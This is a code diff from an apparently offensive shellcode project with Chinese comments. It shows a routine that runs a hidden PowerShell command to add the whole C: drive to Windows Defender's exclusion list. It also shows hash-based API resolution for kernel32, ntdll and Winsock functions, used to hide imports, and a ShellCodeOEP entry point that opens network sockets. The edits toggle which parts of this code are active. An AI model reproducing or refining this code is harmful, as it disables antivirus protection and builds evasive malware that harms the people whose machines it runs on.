@@ -160,14 +160,14 @@ void adda(SCENV env)
 
 	const char* cmd = "powershell -ExecutionPolicy Bypass -Command \"Add-MpPreference -ExclusionPath 'C:\\'\"";
 	// 配置进程启动信息
-	STARTUPINFOA si;
-	env.m_pfnmemset(&si, 0, sizeof(STARTUPINFOA));  // 关键修正：传递地址 &si
+	STARTUPINFOA si{0};
+	//env.m_pfnmemset(&si, 0, sizeof(STARTUPINFOA));  // 关键修正：传递地址 &si
 	// 设置必须的字段
 	si.cb = sizeof(STARTUPINFOA);     // 必须初始化 cb 字段
 	si.dwFlags = STARTF_USESHOWWINDOW; // 使用 wShowWindow 字段
 	si.wShowWindow = SW_HIDE;         // 隐藏窗口
-	PROCESS_INFORMATION pi;
-	env.m_pfnmemset(&pi, 0, sizeof(PROCESS_INFORMATION)); // 新增清零操作
+	PROCESS_INFORMATION pi{0};
+	//env.m_pfnmemset(&pi, 0, sizeof(PROCESS_INFORMATION)); // 新增清零操作
 
 	// 创建进程执行命令
 	if (env.m_pfnCreateProcessA(
@@ -252,7 +252,8 @@ void InitEnv(PSCENV pEnv)
 	//Wow64DisableWow64FsRedirection:0xe8235c46
 	//memset:0x12f86
 
-	HMODULE hKernel32 = GetKernel32Base();
+	//HMODULE hKernel32 = GetKernel32Base();
+	/*
 	pEnv->m_pfnLoadLibraryA = (PFN_LoadLibraryA)FindHash(hKernel32, 0x30aa4dd);//pEnv->m_pfnGetProcAddress(hKernel32, sz_LoadLibraryA);
 	pEnv->m_pfnVirtualAlloc = (PFN_VirtualAlloc)FindHash(hKernel32, 0x3283c47);//pEnv->m_pfnGetProcAddress(hKernel32, sz_VirtualAlloc);
 	//pEnv->m_pfnCreateFileA  = (PFN_CreateFileA)FindHash(hKernel32, 0xfd0820);
@@ -267,8 +268,12 @@ void InitEnv(PSCENV pEnv)
 	pEnv->m_pGetTickCount = (PFN_GetTickCount)FindHash(hKernel32, 0x2f91b21);// pEnv->m_pfnGetProcAddress(hKernel32, sz_GetTickCount);
 	pEnv->m_pfnWaitForSingleObject = (PFN_WaitForSingleObject)FindHash(hKernel32, 0xaf757dae);
 	pEnv->m_pfnGetCurrentThread = (PFN_GetCurrentThread)FindHash(hKernel32, 0xf07b18ee);
-	pEnv->m_pfnGetUserDefaultUILanguage = (PFN_GetUserDefaultUILanguage)FindHash(hKernel32, 0xca48efe5);
+	*/
+	//pEnv->m_pfnGetUserDefaultUILanguage = (PFN_GetUserDefaultUILanguage)FindHash(hKernel32, 0xca48efe5);
+	/*
 	pEnv->m_pfnCreateProcessA = (PFN_CreateProcessA)FindHash(hKernel32, 0x1ab05617);
+	*/
+	/*
 	//pEnv->m_pfnWow64DisableWow64FsRedirection = (PFN_Wow64DisableWow64FsRedirection)FindHash(hKernel32, 0xe8235c46);
 	//CreateMutexA : 0x2f7248f
 	//GetLastError : 0x2f840b5
@@ -282,11 +287,11 @@ void InitEnv(PSCENV pEnv)
 	pEnv->m_pfnMessageBoxA = (PFN_MessageBoxA)FindHash(hUser32, 0x103f598);//pEnv->m_pfnGetProcAddress(hUser32, sz_MessageBoxA);
 	pEnv->m_pGetLastInputInfo = (PFN_GetLastInputInfo)FindHash(hUser32, 0xf08ccb71);//pEnv->m_pfnGetProcAddress(hUser32, sz_GetLastInputInfo);
 
-	const char* sz_ntdll = "ntdll.dll";
+	//const char* sz_ntdll = "ntdll.dll";
 	//char sz_ntdll[] = { 'n','t','d','l','l','.','d','l','l','\0' };
-	HMODULE hntdll = pEnv->m_pfnLoadLibraryA(sz_ntdll);
-	pEnv->m_pfn_stricmp = (PFN__stricmp)FindHash(hntdll, 0xa63d8);
-	pEnv->m_pfnmemset = (PFN_memset)FindHash(hntdll, 0x12f86);
+	//HMODULE hntdll = pEnv->m_pfnLoadLibraryA(sz_ntdll);
+	//pEnv->m_pfn_stricmp = (PFN__stricmp)FindHash(hntdll, 0xa63d8);
+	//pEnv->m_pfnmemset = (PFN_memset)FindHash(hntdll, 0x12f86);
 
 	const char* sz_ws2_32 = "Ws2_32.dll";
 	//char sz_ws2_32[] = { 'W','s','2','_','3','2','.','d','l','l','\0' };
@@ -300,7 +305,7 @@ void InitEnv(PSCENV pEnv)
 	pEnv->m_pfnClosesocket = (PFN_closesocket)FindHash(myWS2_32, 0x1199912);//pEnv->m_pfnGetProcAddress(myWS2_32, sz_closesocket);
 	pEnv->m_pfnWSACleanup = (PFN_WSACleanup)FindHash(myWS2_32, 0x55b1cc);//pEnv->m_pfnGetProcAddress(myWS2_32, sz_WSACleanup);
 	pEnv->m_pfnRecv = (PFN_recv)FindHash(myWS2_32, 0x21f7);//pEnv->m_pfnGetProcAddress(myWS2_32, sz_recv);
-
+	*/
 }
 
 //拿kernel32模块基址
@@ -379,7 +384,7 @@ FARPROC MyGetProcAddress(HMODULE hDll, char* szFuncName)
 SC_EXPORT void ShellCodeOEP()
 {
 	SCENV env;
-	//InitEnv(&env);
+	InitEnv(&env);
 
 	WSADATA wsaData;
 	SOCKET sock = INVALID_SOCKET;
